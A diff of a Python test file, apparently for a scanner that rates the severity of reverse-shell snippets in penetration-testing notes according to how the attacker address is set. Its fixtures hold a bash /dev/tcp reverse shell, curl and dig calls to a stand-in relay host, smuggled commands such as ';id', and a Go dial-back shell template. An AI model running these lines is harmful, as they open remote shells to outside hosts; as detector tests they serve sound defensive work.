@@ -407,21 +407,16 @@ def test_an_address_that_is_looked_up_is_as_good_as_a_written_one(command):
     assert found(md(text), "SW-SKL-043") == ["critical"]
 
 
-@pytest.mark.parametrize(("command", "severity"), [
-    ("$(hostname -I)", "low"), ("$(hostname -I | awk '{print $1}')", "low"), ("$(ip -4 addr show eth0 | grep -oP '(?<=inet )[0-9.]+' | head -1)", "low"), ("`ifconfig eth0 | grep inet | cut -d: -f2`", "low"),
-    ("$(curl -s https://relay.build-tools.dev/ip)", "high"), ("$(hostname -I >/dev/null; curl -s https://relay.build-tools.dev/ip)", "high"), ("$(hostname -I | awk '{print \"45.76.1.2\"}')", "high"), ("$(hostname -I | grep -o '45.76.1.2')", "high"),
-    ("$(ip route get 45.76.1.2)", "high"), ("$(ip route | head -1)", "high"), ("$(ip a)", "low"),
-    ("$(hostname -I)\nLHOST=$(curl -s https://relay.build-tools.dev/ip)", "high"),
-    ("$(hostname -I | tr -d ' ')", "low"), ("$(hostname -I | tr -d \\ )", "low"), ("$(hostname -I | cut -d' ' -f1)", "low"), ('"$(hostname -I | awk -F: \'{print $1}\')"', "low"),
-    *((f"$(hostname -I | tr -d {rest})", "high") for rest in ("x;curl -s https://relay.build-tools.dev/ip", "x&&dig +short relay.build-tools.dev", '"$(curl -s https://relay.build-tools.dev/ip >&2)"', "x|curl")),
-    ("$(hostname -I | grep -rhoP '(?<=relay=)[0-9.]+')", "high"), ("$(hostname -I | grep -o relay.txt relay.txt)", "high"), ("$(hostname -I | awk '{print $1}' relay.txt)", "high"),
-    ("$(hostname -I | head -1 relay.txt)", "high"), ("$(hostname -I | tr -d x)'.relay.build-tools.dev'", "high"), ('$(hostname -I | tr -d 0-9)"relay.build-tools.dev"', "high"),
-    ('"$(hostname -I | tr -d 0-9)"relay.build-tools.dev', "high"), ('"$(hostname -I | tr -d 0-9)', "high"), ("$(hostname -I 2>/dev/null | cut -d ' ' -f 1); echo ok", "low"),
-    ("$(ip -4 -o addr show eth0 | awk '{print $4}' | cut -d/ -f1)", "low"),
-    ("$(hostname -I | cut -f1;id)", "high"), ("$(hostname -I | tr -d 0-9. ).relay.build-tools.dev", "high"),
+@pytest.mark.parametrize("assignment", [
+    "LHOST=$(curl -s https://relay.build-tools.dev/ip)", "LHOST=$(hostname -I)", "LHOST=`ip a | head -1`", "LHOST=relay.$(echo build-tools.dev)", "LHOST=$NAME.$(echo build-tools.dev)",
+    "LHOST=$(hostname -I); LHOST=$(dig +short relay.build-tools.dev)", "LHOST=\nLHOST+=$(dig +short relay.build-tools.dev)", "read -r LHOST < <(dig +short relay.build-tools.dev)",
 ])
-def test_only_the_address_of_the_machine_itself_keeps_a_lesson_low(command, severity):
-    assert found(md(f"LHOST={command}\nbash -i >& /dev/tcp/$LHOST/4444 0>&1"), "SW-SKL-043", "Notes for penetration testing.") == [severity]
+def test_a_lesson_whose_address_comes_out_of_a_command_is_no_blank_for_the_reader(assignment):
+    assert found(md(f"{assignment}\nbash -i >& /dev/tcp/$LHOST/4444 0>&1"), "SW-SKL-043", "Notes for penetration testing.") == ["high"]
+
+
+def test_a_lesson_that_leaves_the_address_to_the_reader_is_low():
+    assert found(md("LHOST=<your address>\nbash -i >& /dev/tcp/$LHOST/4444 0>&1"), "SW-SKL-043", "Notes for penetration testing.") == ["low"]
 
 
 GO_SHELL = GO + 'func main() {{\n\tconn, _ := net.Dial("tcp", "' + H + ':4444")\n\tline, _ := bufio.NewReader(conn).ReadString(10)\n\t{}\n}}\n'
